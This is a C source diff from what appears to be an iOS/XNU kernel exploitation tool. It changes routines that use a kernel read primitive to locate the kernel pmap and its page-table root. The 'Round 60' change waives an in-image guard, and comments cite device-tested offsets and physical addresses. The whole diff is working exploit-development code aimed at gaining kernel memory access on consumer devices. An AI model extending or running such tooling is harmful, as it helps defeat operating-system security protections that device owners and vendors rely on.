@@ -224,9 +224,18 @@ static bool ds_pmap_root_pair_ok(uint64_t pmap, uint64_t kernel_base,
     // 0x24F8770, 0x278 B from the device-proven tasks-queue head, same live __DATA
     // page). The kernel scan passes allow_image only after identifying the kernel map
     // by its fixed kernel-VM links range, so the targeted read happens in exactly one
-    // structural situation, on a live global the kernel itself uses. Every downstream
-    // round-58 check still applies (tte outside the image, ttep DRAM PA, alignment),
-    // plus the bias cross-check against the self pmap measured this boot.
+    // structural situation, on a live global the kernel itself uses.
+    //
+    // Round 60 extension, also device-proven (round-59 log, rc=-106 run): the read
+    // returned the coherent pair tte = kernel_base + 0x1D28000, ttep = 0x80548C000,
+    // bias 0xFFFFFFE820000000 (16K-aligned, tte == ttep + bias) — the kernel root
+    // table is ALSO a static in-image object (the kernel pmap is built in
+    // pmap_bootstrap before the DRAM allocator exists). Its page is live kernel data
+    // — the kernel translates every kernel VA through it. On the allow_image path the
+    // tte-in-image refusal below is therefore waived; EVERY other check still applies
+    // (tte kernel VA, ttep a DRAM PA, 64B alignment, 16K bias, plus the bias
+    // cross-check against the self pmap measured this boot), and the alias walk's own
+    // guard is relaxed only through the verified ds_physmap.allow_image_root flag.
     *why = "candidate inside the kernel image";
     if (ds_in_kernel_image(pmap, kernel_base)) {
         if (!allow_image) { return false; }
@@ -240,7 +249,7 @@ static bool ds_pmap_root_pair_ok(uint64_t pmap, uint64_t kernel_base,
     *why = "tte not a kernel VA";
     if (!ds_kernel_va(tte)) { return false; }
     *why = "tte inside the kernel image";
-    if (ds_in_kernel_image(tte, kernel_base)) { return false; }
+    if (ds_in_kernel_image(tte, kernel_base) && !allow_image) { return false; }
     *why = "ttep not a DRAM physical address";
     if (!ds_physmap_pa_in_dram(ttep)) { return false; }
     *why = "bias/page";
@@ -345,18 +354,23 @@ typedef struct ds_pmap_candidate {
 /// root can be a full page, for which the selector's first pick, subpage_l1, is the
 /// WRONG read and walks garbage; with the round-55 DRAM-window validation a wrong
 /// geometry fails safely instead of panicking). Only a true kernel pmap passes.
+/// Round 60: `allow_image_root` comes from the kernel-VM map match and reaches the
+/// alias walk through ds_physmap.allow_image_root — the static kernel_pmap root IS
+/// an in-image object (device: tte = kernel_base + 0x1D28000, a live 16K root page).
 static bool ds_test_kernel_pmap(uint64_t pmap, uint64_t kernel_base, uint64_t bias,
-                                uint64_t probe_va, ds_pmap_candidate *out) {
+                                uint64_t probe_va, bool allow_image_root,
+                                ds_pmap_candidate *out) {
     uint64_t root_va = ds_read_ptr_checked(pmap + 0x00, "pmap.tte");
     if (!ds_kernel_va(root_va)) { return false; }
     // Round 58: pair_ok refuses an image-internal root first; this is defense in
-    // depth before the alias walk dereferences root_va + index*8.
-    if (ds_in_kernel_image(root_va, kernel_base)) { return false; }
+    // depth before the alias walk dereferences root_va + index*8. Round 60: waived
+    // only on the verified kernel_pmap path (allow_image_root), never for user roots.
+    if (ds_in_kernel_image(root_va, kernel_base) && !allow_image_root) { return false; }
 
     const ds_geometry *candidates[2] = { &ds_geometry_subpage_l1, &ds_geometry_full_l1 };
     const ds_geometry *geometry = NULL;
     if (!ds_physmap_proven_word_multi(candidates, 2, root_va, bias, probe_va,
-                                      ds_kread64, &geometry)) { return false; }
+                                      ds_kread64, allow_image_root, &geometry)) { return false; }
 
     out->pmap = pmap;
     out->root_va = root_va;
@@ -407,7 +421,7 @@ static bool ds_kernel_task_scan(uint64_t task, uint64_t kernel_base,
                        (unsigned long long)pmap, why);
                 continue;
             }
-            if (ds_test_kernel_pmap(pmap, kernel_base, bias, probe_va, out)) { return true; }
+            if (ds_test_kernel_pmap(pmap, kernel_base, bias, probe_va, kernel_vm_map, out)) { return true; }
         }
     }
     return false;
